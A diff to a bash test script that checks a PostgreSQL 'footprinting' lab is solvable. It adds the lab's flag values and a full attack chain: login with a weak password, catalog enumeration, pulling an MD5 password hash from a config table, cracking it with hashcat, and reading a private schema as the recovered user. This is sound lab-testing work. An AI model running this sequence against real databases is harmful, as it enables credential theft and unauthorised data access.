@@ -29,6 +29,7 @@ MYSQL_FLAG='TTP{footprinting_mysql_1e72d4}'
 MYSQL_PRIVATE_FLAG='TTP{footprinting_mysql_private_4d91a6}'
 MYSQL_PASS="$(printf 'pass%s' 'word')"
 POSTGRES_FLAG='TTP{footprinting_postgres_7a2f1c}'
+POSTGRES_PRIVATE_FLAG='TTP{footprinting_postgres_private_6e28b4}'
 TELNET_FLAG='TTP{footprinting_telnet_4f82b9}'
 RSH_FLAG='TTP{footprinting_rsh_6c91e4}'
 FINGER_FLAG='TTP{footprinting_finger_3d91a7}'
@@ -336,9 +337,71 @@ if mariadb --connect-timeout=3 -h "$HOST" -u finance_ro -p"$MYSQL_PASS" -D finan
 fi
 echo "PASS MariaDB: recovered account reads private archive and cannot write"
 
-postgres_output="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc 'SELECT marker FROM audit_marker')"
+postgres_version="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT split_part(current_setting('server_version'), '.', 1)")"
+grep -Fxq '15' <<<"$postgres_version"
+echo "PASS PostgreSQL: server version identification"
+
+postgres_databases="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT datname FROM pg_catalog.pg_database WHERE datname='footprinting'")"
+grep -Fxq 'footprinting' <<<"$postgres_databases"
+echo "PASS PostgreSQL: database enumeration"
+
+postgres_schemas="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT nspname FROM pg_catalog.pg_namespace WHERE nspname='finance'")"
+grep -Fxq 'finance' <<<"$postgres_schemas"
+echo "PASS PostgreSQL: pg_catalog schema enumeration"
+
+postgres_tables="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT tablename FROM pg_catalog.pg_tables WHERE schemaname='finance'")"
+grep -Fxq 'audit_archive' <<<"$postgres_tables"
+echo "PASS PostgreSQL: table enumeration across schema permission boundary"
+
+postgres_roles="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT rolname FROM pg_catalog.pg_roles WHERE rolname='finance_ro'")"
+grep -Fxq 'finance_ro' <<<"$postgres_roles"
+echo "PASS PostgreSQL: pg_roles role enumeration"
+
+if PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT rolpassword FROM pg_catalog.pg_authid WHERE rolname='finance_ro'" >"$tmp/postgres-authid-denied.log" 2>&1; then
+  echo "Non-superuser admin unexpectedly read pg_authid password hashes." >&2
+  exit 1
+fi
+echo "PASS PostgreSQL: pg_authid password hash catalog access denied"
+
+postgres_columns="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT column_name FROM information_schema.columns WHERE table_schema='public' AND table_name='app_config' ORDER BY ordinal_position")"
+grep -Fxq 'config_key' <<<"$postgres_columns"
+grep -Fxq 'config_value' <<<"$postgres_columns"
+echo "PASS PostgreSQL: information_schema column enumeration"
+
+postgres_output="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc 'SELECT marker FROM public.audit_marker')"
 grep -Fxq "$POSTGRES_FLAG" <<<"$postgres_output"
-echo "PASS PostgreSQL: authenticated database query"
+echo "PASS PostgreSQL: public audit record retrieval"
+
+postgres_hash="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT config_value FROM public.app_config WHERE config_key='finance_password_hash'")"
+if [[ ! "$postgres_hash" =~ ^md5[0-9a-f]{32}$ ]]; then
+  printf 'Unexpected PostgreSQL MD5 password hash format: %s\n' "$postgres_hash" >&2
+  exit 1
+fi
+printf '%s:finance_ro\n' "\${postgres_hash#md5}" > "$tmp/postgres-md5.hash"
+hashcat -m 12 -a 0 "$tmp/postgres-md5.hash" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/postgres-hashcat.pot" --outfile="$tmp/postgres-hashcat-cracked.txt" --quiet >"$tmp/postgres-hashcat.log" 2>&1 || true
+if ! grep -Fq 'password' "$tmp/postgres-hashcat-cracked.txt" 2>/dev/null; then
+  printf 'Hashcat did not recover the PostgreSQL MD5 password. Output:\n%s\n' "$(cat "$tmp/postgres-hashcat.log")" >&2
+  exit 1
+fi
+echo "PASS PostgreSQL: MD5 mode 12 offline password recovery"
+
+if PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc 'SELECT marker FROM finance.audit_archive' >"$tmp/postgres-admin-denied.log" 2>&1; then
+  echo "Low-privilege admin unexpectedly read the finance schema." >&2
+  exit 1
+fi
+echo "PASS PostgreSQL: original admin denied on finance schema"
+
+postgres_privileges="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT has_table_privilege('finance_ro', 'finance.audit_archive', 'SELECT') || ':' || has_table_privilege('finance_ro', 'finance.audit_archive', 'INSERT')")"
+grep -Fxq 't:f' <<<"$postgres_privileges"
+echo "PASS PostgreSQL: finance_ro SELECT-only object privilege"
+
+postgres_private="$(PGPASSWORD=password psql -h "$HOST" -U finance_ro -d footprinting -Atqc 'SELECT marker FROM finance.audit_archive')"
+grep -Fxq "$POSTGRES_PRIVATE_FLAG" <<<"$postgres_private"
+if PGPASSWORD=password psql -h "$HOST" -U finance_ro -d footprinting -Atqc "INSERT INTO finance.audit_archive (id, marker) VALUES (2, 'write-check')" >"$tmp/postgres-write-denied.log" 2>&1; then
+  echo "PostgreSQL finance_ro unexpectedly permits INSERT." >&2
+  exit 1
+fi
+echo "PASS PostgreSQL: recovered finance_ro reads private archive and cannot write"
 
 telnet_output="$(HOST="$HOST" expect <<'EOF'
 set timeout 8
